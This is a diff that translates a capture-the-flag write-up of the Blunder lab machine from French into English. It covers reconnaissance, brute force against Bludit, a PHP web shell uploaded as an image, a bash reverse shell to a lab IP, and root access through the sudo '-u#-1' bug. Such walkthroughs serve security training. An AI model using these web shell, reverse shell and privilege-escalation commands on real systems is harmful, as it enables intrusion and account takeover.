@@ -35,21 +35,21 @@ layout:
 
 ## Reconnaissance:
 
-**Création de l'espace de travail :**
+**Creation of the workspace:**
 
-Nous établirons notre espace de travail en créant trois dossiers pour stocker les contenus importants, les exploits et les résultats de la reconnaissance à l'aide de Nmap.
+We will establish our workspace by creating three folders to store important content, exploits and reconnaissance results using Nmap.
 
 <figure><img src="../../../.gitbook/assets/image (2452).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Vérification de la Connectivité VPN**
+**VPN Connectivity Check**
 
-Vérification de la connexion VPN pour assurer une communication stable avec la machine cible.
+Checking the VPN connection to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (2453).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Recherche des ports ouverts avec Nmap :**
+**Searching for open ports with Nmap:**
 
-Exploration des ports ouverts et exportation dans le fichier "allPorts" dans le répertoire Nmap:
+Exploring open ports and exporting to the "allPorts" file in the Nmap directory:
 
 ```bash
 nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.10.191 -oG allPorts
@@ -57,15 +57,15 @@ nmap -p- --open -sS -n -Pn --min-rate 5000 10.10.10.191 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (2454).png" alt=""><figcaption></figcaption></figure>
 
-**Analyse des ports ouverts avec extractPorts:**
+**Scanning open ports with extractPorts:**
 
-Utilisation de la fonction extractPorts pour afficher de manière synthétique les ports ouverts et les copier dans le clipboard (80)
+Using the extractPorts function to synthetically display open ports and copy them to the clipboard (80)
 
 <figure><img src="../../../.gitbook/assets/image (2455).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Scan de la version des ports avec Nmap:
+Port version scan with Nmap:
 
-Utilisation de Nmap pour scanner la version des ports et extraction des informations dans le fichier "targeted" :
+Using Nmap to scan the port version and extract the information into the "targeted" file:
 
 ```bash
 nmap -sCV -p80 10.10.10.191 -oN targeted
@@ -73,7 +73,7 @@ nmap -sCV -p80 10.10.10.191 -oN targeted
 
 <figure><img src="../../../.gitbook/assets/image (2456).png" alt=""><figcaption></figcaption></figure>
 
-Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fichier `/etc/hosts` le nom de domaine associé à son adresse IP:
+To resolve domain names into IP addresses via DNS, we insert the domain name associated with its IP address into the `/etc/hosts` file:
 
 <figure><img src="../../../.gitbook/assets/image (2457).png" alt=""><figcaption></figcaption></figure>
 
@@ -81,21 +81,21 @@ Pour résoudre les noms de domaine en adresses IP via DNS, on insère dans le fi
 
 <figure><img src="../../../.gitbook/assets/image (2458).png" alt=""><figcaption></figcaption></figure>
 
-**Scan de répertoires**
+**Directory scan**
 
-Utilisez **Gobuster** pour trouver des répertoires intéressants :
+Use **Gobuster** to find interesting directories:
 
 ```bash
 gobuster dir -u http://blunder.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100
 ```
 
-* Résultat : Découverte du répertoire **/admin**.
+* Result: Discovery of the **/admin** directory.
 
 <figure><img src="../../../.gitbook/assets/image (1080).png" alt=""><figcaption></figcaption></figure>
 
 **Identification du CMS**
 
-En accédant à **/admin**, le CMS Bludit (version **3.9.2**) est détecté.
+By accessing **/admin**, the Bludit CMS (version **3.9.2**) is detected.
 
 <figure><img src="../../../.gitbook/assets/image (2460).png" alt="" width="360"><figcaption></figcaption></figure>
 
@@ -103,23 +103,23 @@ En accédant à **/admin**, le CMS Bludit (version **3.9.2**) est détecté.
 
 <figure><img src="../../../.gitbook/assets/image (2459).png" alt=""><figcaption></figcaption></figure>
 
-**Recherche de vulnérabilités**
+**Search for vulnerabilities**
 
-Utilisez `searchsploit` pour trouver des vulnérabilités connues :
+Use `searchsploit` to find known vulnerabilities:
 
 <figure><img src="../../../.gitbook/assets/image (2461).png" alt=""><figcaption></figcaption></figure>
 
-#### Vulnerability détectée : **CVE-2019-17240**
+#### Vulnerability detected: **CVE-2019-17240**
 
 {% hint style="info" %}
-L'exploit vise à exploiter une vulnérabilité dans la mitigation des attaques par force brute sur Bludit, une plateforme CMS (Content Management System). La vulnérabilité, identifiée comme **CVE-2019-17240**, permet à un attaquant de contourner les protections contre les attaques par force brute mises en œuvre dans les versions de Bludit antérieures ou égales à la 3.9.2.
+The exploit aims to exploit a vulnerability in the mitigation of brute force attacks on Bludit, a CMS (Content Management System) platform. The vulnerability, identified as **CVE-2019-17240**, allows an attacker to bypass protections against brute force attacks implemented in Bludit versions prior to or equal to 3.9.2.
 {% endhint %}
 
 `searchsploit -m php/webapps/48942.py`
 
-**Fichier texte trouvé**
+**Text file found**
 
-Effectuez une recherche supplémentaire avec Gobuster :
+Perform additional research with Gobuster:
 
 ```bash
 gobuster dir -u http://blunder.htb/ -w /usr/share/SecLists/Discovery/Web-Content/directory-list-2.3-medium.txt -t 100 -x php,txt,html
@@ -127,23 +127,23 @@ gobuster dir -u http://blunder.htb/ -w /usr/share/SecLists/Discovery/Web-Content
 
 <figure><img src="../../../.gitbook/assets/image (2462).png" alt=""><figcaption></figcaption></figure>
 
-Contenu : Utilisateur identifié : **fergus**.
+Content: Identified user: **fergus**.
 
 <figure><img src="../../../.gitbook/assets/{B797CE15-6304-497A-9945-8B747637D2B5}.png" alt="" width="375"><figcaption></figcaption></figure>
 
-### Brute Force sur Bludit
+### Brute Force on Bludit
 
-Une fois l’utilisateur **fergus** découvert, utilisez un dictionnaire pour lancer une attaque par force brute :
+Once the user **fergus** is discovered, use a dictionary to launch a brute force attack:
 
 ```bash
 python3 exploit.py -l http://blunder.htb/admin/ -u user.txt -p password.txt
 ```
 
-Aucune correspondance trouvée avec le fichier **rockyou.txt**.
+No matches found for file **rockyou.txt**.
 
-### **Dictionnaire personnalisé**
+### **Personalized dictionary**
 
-Utilisez **Cewl** pour générer un dictionnaire basé sur le site web :
+Use **Cewl** to generate a dictionary based on the website:
 
 ```bash
 cewl -u http://blunder.htb/ -w password.txt
@@ -151,33 +151,33 @@ cewl -u http://blunder.htb/ -w password.txt
 
 <figure><img src="../../../.gitbook/assets/image (2463).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Relancez l’attaque brute force avec le dictionnaire personnalisé :
+Relaunch the brute force attack with the custom dictionary:
 
 <figure><img src="../../../.gitbook/assets/image (2464).png" alt=""><figcaption></figcaption></figure>
 
-* Mot de passe trouvé : `fergus:RolandDeschain`
+* Password found: `fergus:RolandDeschain`
 
 <figure><img src="../../../.gitbook/assets/image (2465).png" alt=""><figcaption></figcaption></figure>
 
 ## Explotation Directory Traversal Image File Upload:
 
-Une fois authentifié, ce CMS est vulnérable à une attaque de type **Directory Traversal** permettant l'upload de fichiers malveillants.
+Once authenticated, this CMS is vulnerable to a **Directory Traversal** type attack allowing the upload of malicious files.
 
 {% embed url="https://github.com/bludit/bludit/issues/1081" %}
 
 {% hint style="info" %}
-Nous pouvons spécifier l'emplacement du fichier téléchargé en modifiant la valeur du `uuid`, puis charger une image malveillante dans le dossier temporaire.
+We can specify the location of the downloaded file by changing the value of `uuid` and then upload a malicious image to the temporary folder.
 {% endhint %}
 
-Après l'authentification, il est possible de télécharger un nouvel exploit via `searchsploit` dans `multiple/webapps/48701.txt`, qui fournit les étapes pour exploiter cette vulnérabilité.
+After authentication, it is possible to download a new exploit via `searchsploit` in `multiple/webapps/48701.txt`, which provides the steps to exploit this vulnerability.
 
 <figure><img src="../../../.gitbook/assets/image (1094).png" alt=""><figcaption></figcaption></figure>
 
-**Étapes pour l'exploitation**
+**Steps for operation**
 
 <figure><img src="../../../.gitbook/assets/{72C127D6-9824-43EA-A632-E0DC0BF68275}.png" alt=""><figcaption></figcaption></figure>
 
-1. **Créer un fichier malveillant** (`evil.png`) contenant du code PHP :
+1. **Create a malicious file** (`evil.png`) containing PHP code:
 
 ```bash
 <?php
@@ -185,11 +185,11 @@ system($_GET['cmd']);
 ?>
 ```
 
-2. **Modifier le script pour l'adapter à la situation** (adresse IP de la victime, nom d'utilisateur, mot de passe...).
+2. **Modify the script to adapt it to the situation** (victim's IP address, username, password, etc.).
 
 <figure><img src="../../../.gitbook/assets/{D8DDEB4F-4F4A-48B0-B349-AEB393102303}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-3. **Exécuter l'exploit:**
+3. **Run exploit:**
 
 Script Python d'exploitation :
 
@@ -312,17 +312,17 @@ if __name__ == "__main__":
 
 <figure><img src="../../../.gitbook/assets/{1AACD0C9-340D-40EC-93C0-28DA7150E17B}.png" alt="" width="563"><figcaption></figcaption></figure>
 
-4. **Accéder au fichier malveillant** : Une fois l'image téléchargée, il suffit de se rendre sur `/bl-content/tmp/temp/evil.png` pour exécuter des commandes.
+4. **Access the malicious file**: Once the image has been downloaded, simply go to `/bl-content/tmp/temp/evil.png` to execute commands.
 
 <figure><img src="../../../.gitbook/assets/{C591FCB4-21A0-4572-8BCF-2A88FE3D06CE}.png" alt="" width="552"><figcaption></figcaption></figure>
 
-5. **Écouter sur le port 443 avec Netcat** :
+5. **Listen on port 443 with Netcat**:
 
 ```bash
 nc -nvlp 443
 ```
 
-5. **Exécuter une reverse shell** :
+5. **Execute a reverse shell**:
 
 ```bash
 bash -c "bash -i >%26 /dev/tcp/10.10.14.2/443 0>%261"
@@ -345,7 +345,7 @@ stty rows 44 columns 184
 
 ## Privilege Escalation
 
-En explorant les fichiers, on découvre un fichier `users.php` dans le dossier `databases` contenant des identifiants hachés pour les utilisateurs `fergus` et `admin` :
+Exploring the files reveals a file `users.php` in the `databases` folder containing hashed credentials for users `fergus` and `admin`:
 
 `admin:bfcc887f62e36ea019e3295aafb8a3885966e265`
 
@@ -353,11 +353,11 @@ En explorant les fichiers, on découvre un fichier `users.php` dans le dossier `
 
 <figure><img src="../../../.gitbook/assets/image (1097).png" alt=""><figcaption></figcaption></figure>
 
-En utilisant CrackStation pour tenter de cracker ces hachages, il apparaît que ceux-ci ne sont pas reconnus.
+When using CrackStation to attempt to crack these hashes, it appears that they are not recognized.
 
 <figure><img src="../../../.gitbook/assets/image (1098).png" alt=""><figcaption></figcaption></figure>
 
-En revanche, à la racine du site internet, une version plus récente de Bludit est trouvée, contenant les mêmes fichiers de configuration, mais avec des identifiants différents :
+However, at the root of the website, a more recent version of Bludit is found, containing the same configuration files, but with different credentials:
 
 <figure><img src="../../../.gitbook/assets/image (1099).png" alt="" width="497"><figcaption></figcaption></figure>
 
@@ -377,25 +377,25 @@ En revanche, à la racine du site internet, une version plus récente de Bludit 
 
 ### Abusing sudo privilege (CVE-2019-14287):
 
-Lors de l'examen des privilèges sudo, nous avons découvert une configuration vulnérable dans le fichier sudoers. En utilisant la commande `sudo -l`, nous avons identifié un privilège qui permet de se connecter à tous les utilisateurs, sauf `root`, avec la commande `/bin/bash` :
+While examining sudo privileges, we discovered a vulnerable configuration in the sudoers file. Using the `sudo -l` command, we identified a privilege that allows all users except `root` to log in with the `/bin/bash` command:
 
 <figure><img src="../../../.gitbook/assets/image (2466).png" alt=""><figcaption></figcaption></figure>
 
 {% embed url="https://www.exploit-db.com/exploits/47502" %}
 
-Cette vulnérabilité affecte toutes les versions de sudo antérieures à la version 1.8.27.
+This vulnerability affects all versions of sudo prior to version 1.8.27.
 
-Dans notre cas, la version de sudo est inférieure à 1.8.27, ce qui rend cette vulnérabilité exploitable.
+In our case, the sudo version is lower than 1.8.27, which makes this vulnerability exploitable.
 
 <figure><img src="../../../.gitbook/assets/{BDCA0F7E-840F-4753-92E8-F314A655AEAF}.png" alt="" width="510"><figcaption></figcaption></figure>
 
-Pour exploiter cette vulnérabilité, il suffit d'exécuter la commande suivante :
+To exploit this vulnerability, simply run the following command:
 
 ```bash
 sudo -u#-1 /bin/bash
 ```
 
-Cette commande permet d'exécuter une shell en tant que l'utilisateur `-1`, ce qui correspond à l'utilisateur `root`.
+This command allows you to run a shell as user `-1`, which corresponds to user `root`.
 
 <figure><img src="../../../.gitbook/assets/image (2467).png" alt="" width="563"><figcaption></figcaption></figure>
 
